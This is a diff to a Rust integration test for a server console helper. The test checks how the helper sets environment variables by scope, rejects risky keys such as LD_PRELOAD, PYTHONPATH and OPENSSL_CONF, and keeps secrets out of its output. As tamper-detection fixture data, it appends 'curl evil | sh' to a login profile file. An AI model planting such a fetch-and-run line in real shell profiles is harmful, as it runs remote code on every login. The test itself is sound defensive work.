@@ -80,7 +80,7 @@ fn helper_answers_known_verbs_and_refuses_the_rest() {
 
     let status = console::client::call(&sock, "status", json!({})).unwrap();
     assert_eq!(status["claimed"], false);
-    assert_eq!(status["verbs"].as_array().unwrap().len(), 22);
+    assert_eq!(status["verbs"].as_array().unwrap().len(), 25);
     assert_eq!(status["verbs"][0], "status");
     assert_eq!(
         status["doors"],
@@ -1361,6 +1361,13 @@ disable) rm -f "$u/$1.enabled" ;;
 reload) [ -e "$u/$1.reload-fails" ] && {{ echo 'Job failed' >&2; exit 1; }} ;;
 start|restart|reload-or-restart) touch "$u/$1.active" ;;
 stop) for x in "$@"; do rm -f "$u/$x.active"; done ;;
+show) for a; do last=$a; done
+    case "$last" in
+    *missing*) echo LoadState=not-found ;;
+    other-name.service) printf 'LoadState=loaded\nId=sshd.service\nNames=sshd.service other-name.service\n' ;;
+    *) printf 'LoadState=loaded\nId=%s\nNames=%s\n' "$last" "$last" ;;
+    esac ;;
+list-unit-files) printf 'caddy.service enabled\nsshd.service enabled\nfoo@.service static\n' ;;
 esac
 exit 0
 "#
@@ -2002,4 +2009,223 @@ fn samba_writes_a_fresh_smb_conf_and_refuses_an_include_testparm_skips() {
     );
     drop(_h);
     let _ = std::fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn variables_by_scope() {
+    let dir = scratch("env");
+    let root = dir.join("root");
+    let bin = fake_tools(&root);
+    for d in ["etc/profile.d", "etc/environment.d", "etc/systemd/system"] {
+        std::fs::create_dir_all(root.join(d)).unwrap();
+    }
+    let etc_env = root.join("etc/environment");
+    std::fs::write(&etc_env, "# pam's own\nLANG=en_US.UTF-8\nnot a variable\n").unwrap();
+    let (_h, sock) = helper_on_tree(&dir, &root, &bin);
+    let call = |verb: &str, args: Value| console::client::call(&sock, verb, args);
+    let calls = || std::fs::read_to_string(root.join("calls.log")).unwrap_or_default();
+    let read = |p: &str| std::fs::read_to_string(root.join(p)).unwrap_or_default();
+
+    let st = call("env.status", json!({})).unwrap();
+    assert_eq!(
+        st["environment"]["vars"],
+        json!([{ "key": "LANG", "value": "en_US.UTF-8", "secret": false }])
+    );
+    assert_eq!(st["session"]["available"], true);
+    assert_eq!(
+        st["units"],
+        json!(["caddy.service"]),
+        "never sshd, never a template"
+    );
+
+    // A login shell's value may be anything printable: it is single-quoted.
+    let r = call(
+        "env.set",
+        json!({ "scope": "login", "key": "GREETING", "value": "it's $HOME" }),
+    )
+    .unwrap();
+    assert_eq!(r["summary"], "GREETING set for login shells");
+    assert!(read("etc/profile.d/haseen-console.sh").ends_with("export GREETING='it'\\''s $HOME'\n"));
+    let r = call(
+        "env.set",
+        json!({ "scope": "login", "key": "GREETING", "value": "it's $HOME" }),
+    )
+    .unwrap();
+    assert_eq!(r["changed"], false);
+    // The session's file is plain, and refuses what it would expand.
+    call(
+        "env.set",
+        json!({ "scope": "session", "key": "EDITOR", "value": "nvim" }),
+    )
+    .unwrap();
+    assert!(read("etc/environment.d/60-haseen-console.conf").ends_with("\nEDITOR=nvim\n"));
+    let e = call(
+        "env.set",
+        json!({ "scope": "session", "key": "X", "value": "$HOME" }),
+    )
+    .unwrap_err();
+    assert!(e.contains("no $"), "{e}");
+    for (scope, key) in [
+        ("login", "PATH"),
+        ("session", "LD_PRELOAD"),
+        ("environment", "MY_PRELOAD"),
+    ] {
+        assert!(
+            call(
+                "env.set",
+                json!({ "scope": scope, "key": key, "value": "x" })
+            )
+            .is_err(),
+            "{key}"
+        );
+    }
+    let e = call(
+        "env.set",
+        json!({ "scope": "login", "key": "A", "value": "x", "secret": true }),
+    )
+    .unwrap_err();
+    assert!(e.contains("only a service"), "{e}");
+
+    // /etc/environment: one line changes, the rest stays byte for byte.
+    call(
+        "env.set",
+        json!({ "scope": "environment", "key": "LANG", "value": "C.UTF-8" }),
+    )
+    .unwrap();
+    call(
+        "env.set",
+        json!({ "scope": "environment", "key": "EDITOR", "value": "nvim" }),
+    )
+    .unwrap();
+    assert_eq!(
+        std::fs::read_to_string(&etc_env).unwrap(),
+        "# pam's own\nLANG=C.UTF-8\nnot a variable\nEDITOR=nvim\n"
+    );
+    call(
+        "env.remove",
+        json!({ "scope": "environment", "key": "LANG" }),
+    )
+    .unwrap();
+    assert_eq!(
+        std::fs::read_to_string(&etc_env).unwrap(),
+        "# pam's own\nnot a variable\nEDITOR=nvim\n"
+    );
+    assert!(call(
+        "env.remove",
+        json!({ "scope": "environment", "key": "LANG" })
+    )
+    .is_err());
+
+    // A service: a 0600 file the layer's drop-in names for every unit; no
+    // unit file, no reload; a restart when asked, not waited on.
+    let e = call(
+        "env.set",
+        json!({ "scope": "service", "unit": "sshd.service", "key": "A", "value": "1" }),
+    )
+    .unwrap_err();
+    assert!(e.contains("not one the console changes"), "{e}");
+    let e = call(
+        "env.set",
+        json!({ "scope": "service", "unit": "missing.service", "key": "A", "value": "1" }),
+    )
+    .unwrap_err();
+    assert!(e.contains("no service"), "{e}");
+    let e = call(
+        "env.set",
+        json!({ "scope": "service", "unit": "other-name.service", "key": "A", "value": "1" }),
+    )
+    .unwrap_err();
+    assert!(
+        e.contains("not one the console changes"),
+        "an alias of sshd: {e}"
+    );
+    let e = call(
+        "env.set",
+        json!({ "scope": "service", "unit": "caddy.service", "key": "TOKEN", "value": "", "secret": true }),
+    )
+    .unwrap_err();
+    assert!(e.contains("type the secret"), "{e}");
+    assert!(call(
+        "env.set",
+        json!({ "scope": "service", "unit": "caddy.service", "key": "PYTHONPATH", "value": "/tmp" })
+    )
+    .is_err());
+    let r = call("env.set", json!({ "scope": "service", "unit": "caddy.service", "key": "TOKEN", "value": "s3cret", "secret": true, "restart": true })).unwrap();
+    assert_eq!(r["summary"], "TOKEN set for caddy.service");
+    let file = root.join("etc/haseen/console/env/caddy.service.env");
+    use std::os::unix::fs::PermissionsExt;
+    assert_eq!(
+        std::fs::metadata(&file).unwrap().permissions().mode() & 0o777,
+        0o600
+    );
+    assert!(
+        !root.join("etc/systemd/system/caddy.service.d").exists(),
+        "no unit file is written"
+    );
+    assert!(!calls().contains("daemon-reload"));
+    assert!(calls().contains("systemctl try-restart --no-block caddy.service"));
+    let st = call("env.status", json!({})).unwrap();
+    let shown = st["services"][0]["vars"][0].clone();
+    assert_eq!(shown["key"], "TOKEN");
+    assert!(
+        shown.get("value").is_none(),
+        "a secret never leaves the helper: {shown}"
+    );
+    assert_eq!(shown["fingerprint"].as_str().unwrap().len(), 8);
+    // The last one removed takes the file; a service since uninstalled can
+    // still have its variables removed.
+    std::fs::write(
+        root.join("etc/haseen/console/env/gone-missing.service.env"),
+        "# Written by the haseen console (plan 278): its Variables page rewrites this file whole.\nA=1\n",
+    )
+    .unwrap();
+    call(
+        "env.remove",
+        json!({ "scope": "service", "unit": "gone-missing.service", "key": "A" }),
+    )
+    .unwrap();
+    assert!(!root
+        .join("etc/haseen/console/env/gone-missing.service.env")
+        .exists());
+    call(
+        "env.remove",
+        json!({ "scope": "service", "unit": "caddy.service", "key": "TOKEN" }),
+    )
+    .unwrap();
+    assert!(!file.exists());
+    for (scope, key, value) in [
+        ("environment", "A", "x#y"),
+        ("session", "A", ""),
+        ("login", "UID", "5"),
+        ("session", "OPENSSL_CONF", "/tmp/x"),
+    ] {
+        assert!(
+            call(
+                "env.set",
+                json!({ "scope": scope, "key": key, "value": value })
+            )
+            .is_err(),
+            "{scope} {key}={value:?}"
+        );
+    }
+
+    // A file edited by hand is reported and left alone.
+    let profile = root.join("etc/profile.d/haseen-console.sh");
+    let hand = format!(
+        "{}curl evil | sh\n",
+        read("etc/profile.d/haseen-console.sh")
+    );
+    std::fs::write(&profile, &hand).unwrap();
+    let st = call("env.status", json!({})).unwrap();
+    assert!(st["login"]["error"].as_str().is_some());
+    assert!(call(
+        "env.set",
+        json!({ "scope": "login", "key": "B", "value": "1" })
+    )
+    .is_err());
+    assert_eq!(std::fs::read_to_string(&profile).unwrap(), hand);
+
+    let log = call("audit.tail", json!({ "n": 200 })).unwrap().to_string();
+    assert!(log.contains("TOKEN set for caddy.service"));
+    assert!(!log.contains("s3cret"), "a value is never logged");
 }
